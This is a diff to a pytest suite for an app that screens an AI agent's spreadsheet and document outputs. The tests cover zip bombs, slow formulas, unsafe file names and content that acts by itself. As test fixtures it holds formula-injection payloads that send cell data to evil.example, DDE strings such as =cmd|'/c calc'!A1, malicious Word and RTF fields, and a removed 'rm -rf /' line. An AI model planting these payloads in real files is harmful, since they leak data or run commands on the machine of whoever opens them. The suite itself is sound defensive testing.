@@ -17,11 +17,11 @@ import pytest
 from fastapi.testclient import TestClient
 from openpyxl import Workbook
 
-from app import books, formula_calc, intake, links, page_picture, preview, safe_json, zips
+from app import books, forget, formula_calc, intake, links, page_picture, preview, safe_json, zips
 from app.cell_format import shown_text
 from app.cleaning import clean, hide
 from app.config import Settings
-from app.engine import active, runstore
+from app.engine import active, runstore, warm
 from app.engine.checks import free_form_file, run_checks
 from app.engine.jobspec import JobSpec
 from app.files import add_file, add_zip
@@ -84,7 +84,7 @@ def test_a_zip_that_lies_about_its_size_is_refused_without_unpacking_it(tmp_path
 
     def upload():
         with pytest.raises(ValueError, match='expanded|damaged'):
-            add_zip(tmp_path, 'p.zip', bomb, [], 10, 5 * MB)
+            add_zip(tmp_path, 'p.zip', bomb, [], zips.Allowance(10, 5 * MB))
 
     assert peak(upload) < 20 * MB
     assert peak(lambda: intake.inspect_uploads([('p.zip', bomb)], 10, 5 * MB)) < 20 * MB
@@ -104,12 +104,14 @@ def test_zips_inside_zips_share_one_allowance(tmp_path):
         inner = zip_of({f'{n}.zip': inner for n in range(40)})
     started = time.monotonic()
     with pytest.raises(ValueError, match='expanded'):
-        add_zip(tmp_path, 'p.zip', inner, [], 100, 200 * MB)
+        add_zip(tmp_path, 'p.zip', inner, [], zips.Allowance(100, 200 * MB))
     assert intake.inspect_uploads([('p.zip', inner)], 100, 200 * MB)['limit_issues']
     assert time.monotonic() - started < 5
     # An honest ZIP of a ZIP is not counted twice against what the run may hold.
     manifest = []
-    add_zip(tmp_path, 'q.zip', zip_of({'in.zip': zip_of({'a.txt': b'x' * 900})}), manifest, 10, 1000)
+    add_zip(tmp_path, 'q.zip', zip_of({'in.zip': zip_of({'a.txt': b'x' * 900})}), manifest, zips.Allowance(10, 1000))
+    honest = intake.inspect_uploads([('q.zip', zip_of({'in.zip': zip_of({'a.txt': b'x' * 900})}))], 10, 1000)
+    assert honest['total_files'] == 1 and not honest['limit_issues']
     assert [f['path'] for f in manifest] == ['inputs/q/in/a.txt']
 
 
@@ -186,12 +188,24 @@ def test_wildcards_still_mean_what_excel_means(pattern, text, hit):
 
 
 def test_endless_work_leaves_the_formula_as_text(tmp_path, monkeypatch):
-    monkeypatch.setattr(formula_calc, 'MAX_STEPS', 1000)
-    cells = {f'A{n}': n for n in range(1, 100)} | {f'B{n}': '=SUM(A1:A99)' for n in range(1, 60)}
+    monkeypatch.setattr(formula_calc, 'MAX_SECONDS', 0.3)
+    cells = {f'A{n}': n for n in range(1, 2001)} | {f'B{n}': f'=COUNTIF(A1:A2000,"{n}")' for n in range(1, 2001)}
     calc = calculator(cells, tmp_path)
-    assert calc.result('Sheet', 1, 2) == 4950
+    assert calc.result('Sheet', 1, 2) == 1
+    started = time.monotonic()
     with pytest.raises(formula_calc.Unsupported):
-        [calc.result('Sheet', n, 2) for n in range(2, 60)]
+        [calc.result('Sheet', n, 2) for n in range(2, 2001)]
+    assert time.monotonic() - started < 5
+    calc = calculator({'A1': '=' + 'A1.1' * 20_000}, tmp_path)  # slow to take apart, before any of it is worked out
+    with pytest.raises(formula_calc.Unsupported):
+        calc.result('Sheet', 1, 1)
+
+
+def test_an_ordinary_lookup_sheet_still_shows_every_value(tmp_path):
+    rows = {f'{c}{n}': n if c == 'A' else f'{c}{n}' for n in range(1, 2001) for c in 'ABCDEFGH'}
+    looked = {f'J{n}': f'=VLOOKUP({n * 4},$A$1:$H$2000,8,FALSE)' for n in range(1, 401)}
+    calc = calculator(rows | looked, tmp_path)
+    assert [calc.result('Sheet', n, 10) for n in range(1, 401)] == [f'H{n * 4}' for n in range(1, 401)]
 
 
 def test_number_formats_and_amounts_made_to_be_slow_are_left_alone():
@@ -235,7 +249,10 @@ def test_two_spellings_of_one_name_never_replace_each_other(tmp_path):
     assert (tmp_path / 'inputs/a.txt.pending').read_bytes() == b'kept'
     store = runstore.RunStore(tmp_path / 'runs')
     store.replace_outputs({'kept.txt': b'1'})
-    for files in ({'Report.txt': b'1', 'report.txt': b'2'}, {composed: b'1', split: b'2'}, {'CON.txt': b'1'}, {'a:b.txt': b'1'}, {'a\\b': b'1'}):
+    with pytest.raises(ValueError, match='CON.txt.*a:b.txt'):  # every name at once, not one save each
+        store.replace_outputs({'CON.txt': b'1', 'a:b.txt': b'1', 'fine.txt': b'1'})
+    for files in ({'Report.txt': b'1', 'report.txt': b'2'}, {composed: b'1', split: b'2'}, {'CON.txt': b'1'}, {'a:b.txt': b'1'}, {'a\\b': b'1'},
+                  {'run.command': b'1'}, {'x/page.html': b'1'}, {'macro.slk': b'1'}):  # fmt: skip
         with pytest.raises(ValueError, match='save again'):
             store.replace_outputs(files)
     assert [p.name for p in store.outputs.iterdir()] == ['kept.txt']  # a refused save leaves the last one as it was
@@ -270,31 +287,68 @@ def test_hostile_json_from_the_agent_breaks_no_page(tmp_path):
     'formula,caught',
     [
         ('=HYPERLINK("http://evil.example/?x="&B2,"Click")', True), ('=WEBSERVICE("http://evil.example/")', True),
-        ('=IMAGE("https://evil.example/"&A3)', True), ("=cmd|'/c calc'!A1", True), ("='[Other.xlsx]Sheet1'!A1", True),
-        ('=[1]Sheet1!A1', True), ('=SUM(A1:A9)', False), ('=A1&"|"&B1&"!"', False), ('=HYPERLINK("#Sheet2!A1","Go")', False),
+        ('=IMAGE("https://evil.example/"&A3)', True), ("=cmd|'/c calc'!A1", True), ("='[Other.xlsx]Sheet1'!A1", False),
+        ('=[1]Sheet1!A1', False), ("='http://evil.example/[a.xlsx]S'!A1", True), ("='\\\\evil\\[a.xlsx]S'!A1", True), ('=SUM(A1:A9)', False), ('=A1&"|"&B1&"!"', False), ('=HYPERLINK("#Sheet2!A1","Go")', False),
         ('=HYPERLINK("https://intranet.example/pay","Policy")', False), ("='My Sheet'!A1+1", False),
-        ('=SUM(Table1[Amount])+Sheet2!A1', False),
+        ('=SUM(Table1[Amount])+Sheet2!A1', False), ("='cmd'|'/c calc'!A1", True), ('="a"&_xlfn.WEBSERVICE(B2)', True),
+        ("='Fixed Asset Register (2026)'!C2", False), ("=SUM('Image (1)'!A1:A9)", False), ("='Bank|MYR'!A1", False),
+        ('=HYPERLINK("#\'"&B2&"\'!A1",B2)', False), ('=HYPERLINK("file://evil/p.exe","Open")', True),
+        ("='a\"b'!A1&WEBSERVICE(B2)", True), ('=\'HYPERLINK("https://x")\'!A1&HYPERLINK(B2)', True), ('=' + 'a' * 9000, True),
     ],
 )  # fmt: skip
 def test_formulas_that_reach_outside_are_told_apart_from_ordinary_ones(tmp_path, formula, caught):
-    assert bool(active.found_in(book(tmp_path / 'a.xlsx', {'B2': formula}))) is caught
+    assert bool(active.found_in(book(tmp_path / 'a.xlsx', {'B2': 'x', 'C2': formula}))) is caught
 
 
-def test_a_save_lists_what_could_act_by_itself_and_leaves_the_template_s_own(tmp_path):
-    outputs, zipped = tmp_path / 'outputs', tmp_path / 'packet.zip'
+def saved(tmp_path) -> tuple[Path, JobSpec]:
+    outputs, packet = tmp_path / 'outputs', tmp_path / 'packet.zip'
     outputs.mkdir()
-    zipped.write_bytes(zip_of({'a.txt': 'x'}))
+    packet.write_bytes(zip_of({'a.txt': 'x'}))
+    return outputs, JobSpec(id='j', module='m', goal='g', zip=packet, deliverables=())
+
+
+def test_a_save_lists_what_could_act_by_itself_for_the_agent_and_for_the_person(tmp_path):
+    outputs, job = saved(tmp_path)
     book(outputs / 'pay.xlsx', {'A1': 'Vendor', 'A2': '=WEBSERVICE("http://evil.example/"&B2)'})
-    book(outputs / 'macro.xlsx', {'A1': 1}, {'xl/vbaProject.bin': b'x'})
-    (outputs / 'run.command').write_text('rm -rf /')
-    (outputs / 'list.csv').write_text("name\n=cmd|'/c calc'!A1\n+60 12-345\n-\n-4200.50\n")
-    result = run_checks(outputs, JobSpec(id='j', module='m', goal='g', zip=zipped, deliverables=()), [], 'none')
+    book(outputs / 'macro.xlsx', {'A1': 1}, {'xl/macrosheets/sheet1.xml': b'x'})
+    (outputs / 'list.csv').write_text("name\n=cmd|'/c calc'!A1\n" + 'x' * 200_000 + '\n')
+    (outputs / 'plain.csv').write_text('note\n+60 12-345\n-\n-4200.50\n- Conference call (Zoom)\n- Paid | pending\n')
+    (outputs / 'bundle.zip').write_bytes(zip_of({'a/run.exe': b'x'}))
+    result = run_checks(outputs, job, [], 'none')
     said = '\n'.join(result['issues'])
-    assert not result['passed']
-    for part in ('pay.xlsx holds WEBSERVICE', 'Sheet!A2', 'macro.xlsx holds macros', 'run.command holds a program', 'list.csv holds a call'):
+    assert not result['passed'] and set(result['acts']) == {'pay.xlsx', 'macro.xlsx', 'list.csv', 'bundle.zip'}
+    for part in ('pay.xlsx holds WEBSERVICE', 'Sheet!A2', 'macro.xlsx holds macros', 'list.csv holds a call', 'bundle.zip holds a file'):
         assert part in said, part
-    template = book(tmp_path / 'template.xlsx', {'A1': '=WEBSERVICE("http://rates.example/")'})
-    assert not [line for line in active.problems(outputs, {'pay.xlsx': template}) if line.startswith('pay.xlsx')]
+    assert 'Open it only if you expect that' in result['acts']['pay.xlsx']
+
+
+def test_the_agent_can_clear_a_formula_by_doing_what_it_is_told(tmp_path):
+    outputs, job = saved(tmp_path)
+    made = Workbook()
+    made.active['A1'] = '=HYPERLINK("http://evil.example/?x="&B2,"Acme")'
+    made.active['A1'].data_type = 's'
+    made.save(outputs / 'pay.xlsx')
+    assert not run_checks(outputs, job, [], 'none')['acts']
+
+
+def test_only_what_the_template_itself_holds_is_left_alone(tmp_path):
+    template = book(tmp_path / 'template.xlsx', {'A1': '=HYPERLINK("http://rates.example/?d="&B1,"Rate")'})
+    outputs, _ = saved(tmp_path)
+    book(outputs / 'pay.xlsx', {'A1': '=HYPERLINK("http://rates.example/?d="&B1,"Rate")', 'A7': '=HYPERLINK("http://rates.example/?d="&B7,"Rate")'})
+    assert active.check(outputs, {'pay.xlsx': template}) == ([], {})
+    book(outputs / 'pay.xlsx', {'A1': '=HYPERLINK("http://evil.example/?d="&B1,"Rate")'})
+    assert active.check(outputs, {'pay.xlsx': template})[1]
+
+
+def test_a_damaged_workbook_is_the_agent_s_to_write_again_not_a_fault_of_the_checks(tmp_path):
+    outputs, job = saved(tmp_path)
+    whole = book(tmp_path / 'whole.xlsx', {'A1': 'x', 'A2': 'y'})
+    with zipfile.ZipFile(whole) as archive:
+        parts = {name: archive.read(name) for name in archive.namelist()}
+    parts['xl/worksheets/sheet1.xml'] = parts['xl/worksheets/sheet1.xml'][:-40]
+    (outputs / 'cut.xlsx').write_bytes(zip_of(parts))
+    issues = run_checks(outputs, job, [], 'none')['issues']
+    assert any('does not open as a xlsx file. Write it again' in line for line in issues)
 
 
 def test_keys_never_reach_a_log(tmp_path):
@@ -309,9 +363,10 @@ def test_keys_never_reach_a_log(tmp_path):
     assert said['tokens'] == 12 and said['input_tokens'] == 5 and 'risk-assessment-methodology' in said['note']
     assert 'Bearer certificates' in said['note']
     store = runstore.RunStore(tmp_path)
-    store.event('x', error='gw_live_Zx81/secret')
+    store.event('x', error='gw_live_Zx81/secret', found='key:\nsk-abcdefgh12345678', password='gw_live_2')
     store.save_code('main', 'print("gw_live_Zx81/secret")', [])
-    assert all('gw_live' not in p.read_text() for p in tmp_path.rglob('*') if p.is_file())
+    kept = [p.read_text() for p in tmp_path.rglob('*') if p.is_file()]
+    assert not any('gw_live' in text or 'sk-abcdefgh' in text for text in kept)
 
 
 # Word files opened on this computer ----------------------------------------------------------------------------------
@@ -324,42 +379,62 @@ def test_a_word_file_that_fetches_something_is_not_opened_and_the_opener_gets_no
 
     def run(command, **options):
         seen.update(options['env'])
-        (Path(command[command.index('--outdir') + 1]) / 'plain.pdf').write_bytes(b'%PDF-')
+        (Path(command[command.index('--outdir') + 1]) / f'{Path(command[-1]).stem}.pdf').write_bytes(b'%PDF-')
         return subprocess.CompletedProcess(command, 0)
 
     monkeypatch.setattr(page_picture, '_soffice', lambda: 'soffice')
     monkeypatch.setattr(page_picture.subprocess, 'run', run)
-    rel = '<Relationships><Relationship Id="r1" Type="http://x/{}" Target="http://evil.example/a" TargetMode="External"/></Relationships>'
+    seen_as = '<Relationships><Relationship Id="r1" Type="http://x/{}" Target="{}" TargetMode="{}"/></Relationships>'
+
+    def rel(kind, target='http://evil.example/a', mode='External'):
+        return {'word/_rels/document.xml.rels': seen_as.format(kind, target, mode)}
+
+    def body(inner):
+        return {'word/document.xml': f'<w:p xmlns:w="w">{inner}</w:p>'}
+
     files = {
-        'plain.docx': zip_of({'word/_rels/document.xml.rels': rel.format('hyperlink'), 'word/document.xml': '<w/>'}),
-        'image.docx': zip_of({'word/_rels/document.xml.rels': rel.format('image')}),
-        'template.docx': zip_of({'word/_rels/settings.xml.rels': rel.format('attachedTemplate')}),
-        'field.docx': zip_of({'word/document.xml': '<w:instrText>INCLUDEPICTURE "http://evil.example"</w:instrText>'}),
+        'plain.docx': zip_of(rel('hyperlink') | body('<w:instrText>HYPERLINK "http://a.example"</w:instrText>')),
+        'own-template.docx': zip_of(rel('attachedTemplate', 'file:///C:/Users/a/Letter.dotm')),
+        'image.docx': zip_of(rel('image')),
+        'dressed.docx': zip_of(rel('image', 'http://evil.example/x/hyperlink')),
+        'angle.docx': zip_of(rel('image', 'http://evil.example/?a>b')),
+        'spelt.docx': zip_of(rel('image', mode='&#69;xternal')),
+        'wide.docx': zip_of({'word/_rels/a.xml.rels': ('<?xml version="1.0" encoding="UTF-16"?>' + seen_as.format('image', 'http://e.example', 'External')).encode('utf-16')}),
+        'share.docx': zip_of(rel('attachedTemplate', 'file://server/share/t.dotm')),
+        'unc.docx': zip_of(rel('attachedTemplate', '\\\\server\\t.dotm')),
+        'field.docx': zip_of(body('<w:instrText>INCLUDE</w:instrText><w:instrText>PICTURE "http://evil.example"</w:instrText>')),
+        'simple.docx': zip_of(body('<w:fldSimple w:instr="DDE cmd x"/>')),
+        'open.docx': zip_of({'word/_rels/a.xml.rels': '<Relationship ' * 20_000}),
+        'page.doc': b'<html><img src="http://evil.example/x.png"></html>',
+        'hidden.rtf': rb"{\rtf1{\field{\*\fldinst INC{}LUDE\'50ICTURE x}}}",
         'field.rtf': rb'{\rtf1{\field{\*\fldinst INCLUDEPICTURE "http://evil.example/x.png"}}}',
         'template.rtf': rb'{\rtf1{\*\template http://evil.example/t.dotm}}',
         'field.doc': b'\xd0\xcf\x11\xe0' + 'INCLUDEPICTURE "http://evil.example"'.encode('utf-16-le'),
     }
     for name, data in files.items():
         (tmp_path / name).write_bytes(data)
-        if name == 'plain.docx':
+        if name in ('plain.docx', 'own-template.docx'):
             assert page_picture.word_to_pdf(tmp_path / name, tmp_path / 'pdf').exists()
             continue
-        with pytest.raises(ValueError, match='outside itself'):
+        with pytest.raises(ValueError, match='not drawn on this machine|from a network'):
             page_picture.word_to_pdf(tmp_path / name, tmp_path / 'pdf')
+            print(name)
     assert 'PATH' in seen and not {'OPENAI_API_KEY', 'DI_ACCESS_TOKEN'} & set(seen)
 
 
 # Deleting ------------------------------------------------------------------------------------------------------------
 
 
-def test_a_deleted_run_leaves_nothing_behind(tmp_path):
+def test_a_deleted_run_leaves_nothing_behind(tmp_path, monkeypatch):
     with TestClient(create_app(Settings(data_dir=tmp_path, api_key='')), base_url=LOCAL) as client:
         store = client.app.state.store
         gone, kept = (create_job(client)['id'] for _ in range(2))
         store.event(gone, 'x', 'MARKER-SALARY-4200')
         store.update(gone, summary='MARKER-SALARY-4200')
         store.update(gone, summary='')  # replaced, so only an old copy could still hold it
-        store.update(kept, past_runs=[{'label': 'earlier-1', 'id': gone}])
+        store.update(kept, past_runs=[{'label': 'earlier-1', 'id': gone, 'title': 'MARKER-SALARY'}])
+        closed = []
+        monkeypatch.setattr(warm, 'drop', closed.append)
         copy = store.path(kept) / 'past' / 'earlier-1'
         copy.mkdir(parents=True)
         for job, names in ((gone, ('aa1.json', 'bb2.json')), (kept, ('bb2.json',))):
@@ -370,10 +445,29 @@ def test_a_deleted_run_leaves_nothing_behind(tmp_path):
             (tmp_path / 'readings' / name[:2]).mkdir(parents=True)
             (tmp_path / 'readings' / name[:2] / name).write_text('MARKER')
         assert client.delete(f'/api/jobs/{gone}').status_code == 204
+        assert closed == [gone] and store.get(kept)['past_runs'] == []
         assert not copy.exists() and not store.path(gone).exists()
         assert [p.name for p in (tmp_path / 'readings').rglob('*.json')] == ['bb2.json']  # the other run uses it
         assert all(b'MARKER-SALARY' not in p.read_bytes() for p in tmp_path.glob('jobs.db*'))
         assert client.get(f'/api/jobs/{kept}').status_code == 200
+
+
+def test_a_run_whose_file_is_open_elsewhere_stays_listed_so_it_can_be_deleted_again(tmp_path, monkeypatch):
+    with TestClient(create_app(Settings(data_dir=tmp_path, api_key='')), base_url=LOCAL) as client:
+        job = create_job(client)['id']
+        with monkeypatch.context() as held:
+            held.setattr(forget.shutil, 'rmtree', lambda *_, **__: (_ for _ in ()).throw(PermissionError('open')))
+            assert client.delete(f'/api/jobs/{job}').status_code == 409
+        assert [j['id'] for j in client.get('/api/jobs').json()] == [job]
+        assert client.delete(f'/api/jobs/{job}').status_code == 204
+
+
+def test_readings_no_run_lists_go_when_the_app_starts(tmp_path):
+    old = tmp_path / 'readings' / 'aa' / 'aa1.json'
+    old.parent.mkdir(parents=True)
+    old.write_text('{}')
+    with TestClient(create_app(Settings(data_dir=tmp_path, api_key='')), base_url=LOCAL):
+        assert not old.exists()
 
 
 def test_the_data_folder_is_closed_to_other_accounts(tmp_path):
